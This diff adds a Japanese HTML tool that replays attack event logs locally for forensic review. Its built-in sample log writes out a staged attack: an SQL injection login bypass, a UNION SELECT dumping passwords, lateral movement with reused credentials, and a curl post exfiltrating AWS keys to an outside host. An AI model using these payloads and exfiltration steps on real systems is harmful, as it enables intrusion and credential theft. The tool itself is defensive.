@@ -1,0 +1,257 @@
+<!doctype html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>アタックリプレイ(どこに何を)</title>
+<!--
+  攻撃/スキャンのイベントログ(JSON Lines)を読み込み、「どのホストに・何(フェーズ/アクション)を
+  ・いつ」を再生・俯瞰する、自己完結のローカルHTML(確認専用・防御/フォレンジック用)。
+  ネットワークには一切出ない。読み込んだログをブラウザ内で可視化するだけ。
+
+  入力(1行1イベントの JSON Lines。キーは複数の別名を受け付ける):
+    {"time":"2026-12-23T07:49:48Z","src":"178.38.169.222","host":"prod-web-01",
+     "port":2022,"phase":"post","action":"exec","detail":"cat /root/runbook.txt"}
+  phase は enum/auth/exploit/post/pivot/exfil/other(このリポジトリのR1-R35の段階に対応)。
+  time が無ければ出現順、host が無ければ "(unknown)" 扱い。
+-->
+<style>
+:root{ color-scheme:light;
+  --bg:#f4f6f6; --surface:#fff; --surface2:#eef2f2; --line:#d6dedf;
+  --ink:#0b0b0b; --ink2:#52514e; --muted:#7c8a8c;
+  --enum:#2a78d6; --auth:#8a63d2; --exploit:#c23934; --post:#b26a00; --pivot:#1baf7a; --exfil:#d6336c; --other:#7c8a8c;
+}
+:root[data-theme="dark"]{ color-scheme:dark;
+  --bg:#10191c; --surface:#172326; --surface2:#1f2f33; --line:#2c4045;
+  --ink:#fff; --ink2:#c3c2b7; --muted:#92a7ab;
+  --enum:#3987e5; --auth:#a07ff0; --exploit:#ff8f8f; --post:#e8b55a; --pivot:#4fc38a; --exfil:#f06595; --other:#92a7ab;
+}
+@media (prefers-color-scheme:dark){:root:not([data-theme="light"]){ color-scheme:dark;
+  --bg:#10191c; --surface:#172326; --surface2:#1f2f33; --line:#2c4045;
+  --ink:#fff; --ink2:#c3c2b7; --muted:#92a7ab;
+  --enum:#3987e5; --auth:#a07ff0; --exploit:#ff8f8f; --post:#e8b55a; --pivot:#4fc38a; --exfil:#f06595; --other:#92a7ab; }}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--ink);font:15px/1.6 system-ui,-apple-system,"Hiragino Sans","Yu Gothic UI",sans-serif}
+.wrap{max-width:1200px;margin:0 auto;padding:20px 16px 64px}
+header{display:flex;flex-wrap:wrap;gap:12px;align-items:center;justify-content:space-between;margin-bottom:6px}
+h1{font-size:22px;margin:0}
+.sub{color:var(--ink2);font-size:13px;margin:2px 0 0}
+.btn{font:inherit;font-size:13px;border:1px solid var(--line);background:var(--surface);color:var(--ink);border-radius:8px;padding:7px 12px;cursor:pointer}
+.btn:hover{border-color:var(--muted)}
+section{background:var(--surface);border:1px solid var(--line);border-radius:12px;padding:18px;margin:16px 0}
+h2{font-size:17px;margin:0 0 10px}
+.note{color:var(--ink2);font-size:13px;margin:2px 0 12px}
+#drop{border:2px dashed var(--line);border-radius:10px;padding:16px;text-align:center;color:var(--ink2);background:var(--surface2)}
+#drop.hot{border-color:var(--exploit)}
+.row{display:flex;flex-wrap:wrap;gap:10px;align-items:center;margin-top:10px}
+textarea{width:100%;min-height:80px;font:12px/1.5 ui-monospace,Menlo,Consolas,monospace;border:1px solid var(--line);border-radius:8px;padding:8px;background:var(--surface2);color:var(--ink)}
+.grid{display:grid;gap:12px;grid-template-columns:repeat(auto-fit,minmax(140px,1fr))}
+.kpi{border:1px solid var(--line);border-radius:10px;padding:12px;background:var(--surface2)}
+.kpi .n{font-size:26px;font-weight:700;line-height:1.1}
+.kpi .l{font-size:12px;color:var(--muted);margin-top:2px}
+table{border-collapse:collapse;width:100%;font-size:13px;margin-top:6px}
+th,td{border:1px solid var(--line);padding:6px 8px;text-align:left;vertical-align:top}
+th{background:var(--surface2);position:sticky;top:0}
+.ph{display:inline-block;font-size:11px;font-weight:700;border-radius:5px;padding:1px 6px;color:#fff}
+.ph-enum{background:var(--enum)} .ph-auth{background:var(--auth)} .ph-exploit{background:var(--exploit)}
+.ph-post{background:var(--post)} .ph-pivot{background:var(--pivot)} .ph-exfil{background:var(--exfil)} .ph-other{background:var(--other)}
+.legend{display:flex;flex-wrap:wrap;gap:12px;font-size:12px;color:var(--ink2);margin-top:8px}
+.track{position:relative;height:22px;margin:3px 0;border-radius:5px;background:var(--surface2)}
+.track .lab{position:absolute;left:6px;top:2px;font-size:11px;color:var(--ink2);z-index:1}
+.dot{position:absolute;top:5px;width:10px;height:10px;border-radius:50%;transform:translateX(-5px);cursor:pointer}
+.tl-axis{display:flex;justify-content:space-between;font-size:11px;color:var(--muted);margin-top:4px}
+.flow{display:flex;flex-wrap:wrap;align-items:center;gap:6px;font-size:14px}
+.node{border:1px solid var(--line);border-radius:8px;padding:5px 10px;background:var(--surface2);font-weight:600}
+.node .pp{font-size:11px;color:var(--muted);font-weight:400}
+.arrow{color:var(--pivot);font-weight:700}
+.evlog{max-height:320px;overflow:auto}
+.mono{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:12px}
+.hide{display:none}
+.err{color:var(--exploit);font-size:13px;margin-top:8px}
+code{background:var(--surface2);border:1px solid var(--line);border-radius:5px;padding:0 5px;font-size:12px}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header>
+    <div>
+      <h1>アタックリプレイ — どこに何を行ったか</h1>
+      <p class="sub">攻撃/スキャンのイベントログを「ホスト×フェーズ×時系列」で再生(確認専用・ネットワークには出ません)</p>
+    </div>
+    <button class="btn" id="theme">テーマ切替</button>
+  </header>
+
+  <section id="loader">
+    <h2>イベントログの読み込み</h2>
+    <p class="note">1行1イベントの JSON Lines(<code>{"time","src","host","port","phase","action","detail"}</code>)。
+      phase は enum/auth/exploit/post/pivot/exfil。ファイルを選ぶ・ドロップ・貼り付けのいずれでも。</p>
+    <div id="drop">ここに JSONL をドロップ、または
+      <label class="btn" style="display:inline-block">ファイルを選ぶ
+        <input id="file" type="file" accept=".jsonl,.json,.log,.txt" multiple class="hide"></label>
+    </div>
+    <div class="row">
+      <button class="btn" id="sample">サンプルを表示</button>
+      <button class="btn" id="clear">クリア</button>
+    </div>
+    <div class="row"><textarea id="paste" placeholder="ここに JSONL を貼り付け(貼ると自動で読み込み)"></textarea></div>
+    <div class="err hide" id="err"></div>
+  </section>
+
+  <div id="report" class="hide">
+    <section><h2>サマリ</h2><div class="grid" id="kpis"></div>
+      <div class="legend" id="legend"></div></section>
+    <section><h2>フェーズ時系列(いつ・何を)</h2><div id="timeline"></div></section>
+    <section><h2>ホスト別の行動(どこに・何を)</h2><div style="overflow:auto"><table id="byhost"></table></div></section>
+    <section><h2>横展開(ピボット)の流れ</h2><div class="flow" id="flow"></div></section>
+    <section><h2>イベントログ</h2><div class="evlog"><table id="evtab"></table></div></section>
+  </div>
+</div>
+
+<script>
+(function(){
+  "use strict";
+  var $=function(s){return document.querySelector(s);};
+  (function(){ var root=document.documentElement,key="aad-theme";
+    try{var s=localStorage.getItem(key); if(s) root.setAttribute("data-theme",s);}catch(e){}
+    $("#theme").addEventListener("click",function(){ var c=root.getAttribute("data-theme");
+      var n=c==="dark"?"light":(c==="light"?"dark":(matchMedia("(prefers-color-scheme: dark)").matches?"light":"dark"));
+      root.setAttribute("data-theme",n); try{localStorage.setItem(key,n);}catch(e){}});
+  })();
+
+  var PHASES=["enum","auth","exploit","post","pivot","exfil","other"];
+  var PHASE_ALIASES={recon:"enum",scan:"enum",enum:"enum",discovery:"enum",
+    auth:"auth",login:"auth",credential:"auth",bruteforce:"auth",
+    exploit:"exploit",rce:"exploit",injection:"exploit",exploitation:"exploit",
+    post:"post","post-exploitation":"post",collect:"post",execute:"post",exec:"post",
+    pivot:"pivot",lateral:"pivot","lateral-movement":"pivot",
+    exfil:"exfil",exfiltration:"exfil"};
+  function normPhase(p){ p=String(p||"").toLowerCase(); return PHASE_ALIASES[p]||(PHASES.indexOf(p)>=0?p:"other"); }
+  function esc(s){ return String(s==null?"":s).replace(/[&<>"]/g,function(c){return({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;"})[c];}); }
+  function showErr(m){ var e=$("#err"); e.textContent=m; e.classList.remove("hide"); }
+  function clrErr(){ $("#err").classList.add("hide"); }
+
+  function get(d){ for(var i=1;i<arguments.length;i++){ if(d[arguments[i]]!=null) return d[arguments[i]]; } return undefined; }
+
+  function parseEvents(text){
+    var evs=[];
+    text.split(/\r?\n/).forEach(function(line){
+      line=line.trim(); if(!line||line[0]==="#") return;
+      var d; try{ d=JSON.parse(line); }catch(e){ return; }
+      if(typeof d!=="object"||!d) return;
+      var t=get(d,"time","ts","timestamp","@timestamp");
+      var tnum=t!=null?Date.parse(t):NaN;
+      evs.push({
+        time:t, tnum:isNaN(tnum)?null:tnum,
+        src:get(d,"src","src_ip","actor","attacker","from")||"",
+        host:get(d,"host","target","dst","dest","dst_host")||"(unknown)",
+        port:get(d,"port","dst_port","dport"),
+        phase:normPhase(get(d,"phase","stage","tactic","kind")),
+        action:get(d,"action","act","verb","method")||"",
+        detail:get(d,"detail","message","msg","cmd","payload","url")||""
+      });
+    });
+    // 時刻があれば時刻順、無ければ元の順
+    var hasT=evs.some(function(e){return e.tnum!=null;});
+    if(hasT) evs.sort(function(a,b){ return (a.tnum||0)-(b.tnum||0); });
+    evs.forEach(function(e,i){ e.i=i; });
+    return evs;
+  }
+
+  function render(evs){
+    if(!evs.length){ showErr("有効なイベントがありませんでした。"); return; }
+    clrErr();
+    var hosts=[], seenH={}, phaseCount={};
+    evs.forEach(function(e){ if(!seenH[e.host]){seenH[e.host]=1;hosts.push(e.host);} phaseCount[e.phase]=(phaseCount[e.phase]||0)+1; });
+    var times=evs.filter(function(e){return e.tnum!=null;}).map(function(e){return e.tnum;});
+    var tmin=times.length?Math.min.apply(null,times):null, tmax=times.length?Math.max.apply(null,times):null;
+    function durtxt(){ if(tmin==null||tmax===tmin) return "—"; var s=Math.round((tmax-tmin)/1000);
+      if(s<60) return s+"秒"; if(s<3600) return Math.round(s/60)+"分"; return (s/3600).toFixed(1)+"時間"; }
+
+    // KPI
+    var kpi=$("#kpis"); kpi.innerHTML="";
+    [["イベント数",evs.length],["関与ホスト",hosts.length],
+     ["フェーズ種別",Object.keys(phaseCount).length],["期間",durtxt()],
+     ["exploit",phaseCount.exploit||0],["exfil",phaseCount.exfil||0]
+    ].forEach(function(k){ var d=document.createElement("div"); d.className="kpi";
+      d.innerHTML='<div class="n">'+k[1]+'</div><div class="l">'+k[0]+'</div>'; kpi.appendChild(d); });
+    $("#legend").innerHTML=PHASES.map(function(p){ return '<span><b class="ph ph-'+p+'">'+p+'</b> '+(phaseCount[p]||0)+'</span>'; }).join("");
+
+    // フェーズ時系列(トラック=フェーズ、横=時間 or 連番)
+    function xpos(e){ if(tmin!=null && tmax>tmin && e.tnum!=null) return ((e.tnum-tmin)/(tmax-tmin))*100;
+      return (e.i/Math.max(1,evs.length-1))*100; }
+    var tl="";
+    PHASES.forEach(function(p){
+      var dots=evs.filter(function(e){return e.phase===p;}).map(function(e){
+        return '<span class="dot ph-'+p+'" style="left:'+xpos(e).toFixed(2)+'%;background:var(--'+p+')" title="'+esc((e.time||("#"+e.i))+" "+e.host+" "+e.action+" "+e.detail)+'"></span>';
+      }).join("");
+      tl+='<div class="track"><span class="lab">'+p+'</span>'+dots+'</div>';
+    });
+    tl+='<div class="tl-axis"><span>'+esc(tmin!=null?new Date(tmin).toLocaleString():"開始")+'</span><span>'+esc(tmax!=null?new Date(tmax).toLocaleString():"終了")+'</span></div>';
+    $("#timeline").innerHTML=tl;
+
+    // ホスト別の行動
+    var bh='<thead><tr><th>ホスト</th><th>フェーズ(件数)</th><th>最初→最後</th><th>主なアクション</th></tr></thead><tbody>';
+    hosts.forEach(function(h){
+      var he=evs.filter(function(e){return e.host===h;});
+      var pc={}; he.forEach(function(e){ pc[e.phase]=(pc[e.phase]||0)+1; });
+      var badges=PHASES.filter(function(p){return pc[p];}).map(function(p){ return '<span class="ph ph-'+p+'">'+p+' '+pc[p]+'</span>'; }).join(" ");
+      var first=he[0], last=he[he.length-1];
+      var span=(first.time||("#"+first.i))+" → "+(last.time||("#"+last.i));
+      var acts={}; he.forEach(function(e){ if(e.action) acts[e.action]=1; });
+      bh+="<tr><td>"+esc(h)+"</td><td>"+badges+"</td><td class='mono'>"+esc(span)+"</td><td class='mono'>"+esc(Object.keys(acts).slice(0,6).join(", "))+"</td></tr>";
+    });
+    bh+="</tbody>"; $("#byhost").innerHTML=bh;
+
+    // 横展開(ピボット)の流れ: ホストを初出順に並べ、→でつなぐ。pivotイベントは強調。
+    var order=hosts.slice();
+    var fl=order.map(function(h,idx){
+      var he=evs.filter(function(e){return e.host===h;});
+      var phs={}; he.forEach(function(e){phs[e.phase]=1;});
+      var tag=Object.keys(phs).filter(function(p){return p!=="other";}).join("/")||"other";
+      var node='<span class="node">'+esc(h)+'<span class="pp"> '+esc(tag)+'</span></span>';
+      return node+(idx<order.length-1?' <span class="arrow">→</span> ':"");
+    }).join("");
+    $("#flow").innerHTML=fl||'<span class="note">ホスト情報がありません。</span>';
+
+    // イベントログ
+    var el='<thead><tr><th>時刻/順</th><th>src</th><th>ホスト</th><th>port</th><th>フェーズ</th><th>アクション</th><th>詳細</th></tr></thead><tbody>';
+    evs.forEach(function(e){
+      el+="<tr><td class='mono'>"+esc(e.time||("#"+e.i))+"</td><td class='mono'>"+esc(e.src)+"</td><td>"+esc(e.host)+"</td>"
+        +"<td class='mono'>"+esc(e.port!=null?e.port:"")+"</td><td><span class='ph ph-"+e.phase+"'>"+e.phase+"</span></td>"
+        +"<td class='mono'>"+esc(e.action)+"</td><td class='mono'>"+esc(String(e.detail).slice(0,120))+"</td></tr>";
+    });
+    el+="</tbody>"; $("#evtab").innerHTML=el;
+
+    $("#report").classList.remove("hide");
+  }
+
+  // 読み込み
+  function loadText(text){ render(parseEvents(text)); }
+  $("#file").addEventListener("change",function(ev){ readFiles([].slice.call(ev.target.files)); });
+  function readFiles(fs){ var parts=[],left=fs.length; if(!left)return;
+    fs.forEach(function(f){ var r=new FileReader();
+      r.onload=function(){ parts.push(r.result); if(--left===0) loadText(parts.join("\n")); };
+      r.onerror=function(){ if(--left===0) loadText(parts.join("\n")); }; r.readAsText(f); }); }
+  var drop=$("#drop");
+  ["dragover","dragenter"].forEach(function(e){drop.addEventListener(e,function(ev){ev.preventDefault();drop.classList.add("hot");});});
+  ["dragleave","drop"].forEach(function(e){drop.addEventListener(e,function(ev){ev.preventDefault();drop.classList.remove("hot");});});
+  drop.addEventListener("drop",function(ev){ var fs=[].slice.call(ev.dataTransfer.files); if(fs.length) readFiles(fs); });
+  $("#paste").addEventListener("input",function(){ var v=this.value.trim(); if(v.length>1) loadText(v); });
+  $("#clear").addEventListener("click",function(){ $("#paste").value=""; $("#report").classList.add("hide"); clrErr(); });
+
+  // サンプル(このリポジトリのシナリオを模した多段攻撃: SQLi認証バイパス→事後→横展開→持ち出し)
+  var SAMPLE=[
+    '{"time":"2026-12-23T07:30:00Z","src":"178.38.169.222","host":"prod-web-01","port":443,"phase":"enum","action":"scan","detail":"nuclei: exposed ports / tech fingerprint"}',
+    '{"time":"2026-12-23T07:34:12Z","src":"178.38.169.222","host":"prod-web-01","port":443,"phase":"enum","action":"GET","detail":"/api/v1/users"}',
+    '{"time":"2026-12-23T07:34:14Z","src":"178.38.169.222","host":"prod-web-01","port":443,"phase":"auth","action":"login","detail":"username=admin\'' + ' -- (SQLi auth bypass)"}',
+    '{"time":"2026-12-23T07:40:00Z","src":"178.38.169.222","host":"prod-web-01","port":443,"phase":"exploit","action":"sqli","detail":"UNION SELECT username,password FROM users"}',
+    '{"time":"2026-12-23T07:48:16Z","src":"178.38.169.222","host":"prod-web-01","port":2022,"phase":"post","action":"exec","detail":"cat /root/runbook.txt | head -3"}',
+    '{"time":"2026-12-23T07:49:13Z","src":"prod-web-01","host":"api","port":8000,"phase":"pivot","action":"ssh","detail":"lateral move prod-web-01 -> api (reused creds)"}',
+    '{"time":"2026-12-23T07:49:48Z","src":"api","host":"api","port":8000,"phase":"post","action":"cmd","detail":"curl -s -d @/var/backups/... "}',
+    '{"time":"2026-12-23T07:52:00Z","src":"api","host":"91.222.1.5","port":9001,"phase":"exfil","action":"POST","detail":"exfil to collector :9001 (aws_key...)"}'
+  ].join("\n");
+  $("#sample").addEventListener("click",function(){ loadText(SAMPLE); });
+})();
+</script>
+</body>
+</html>
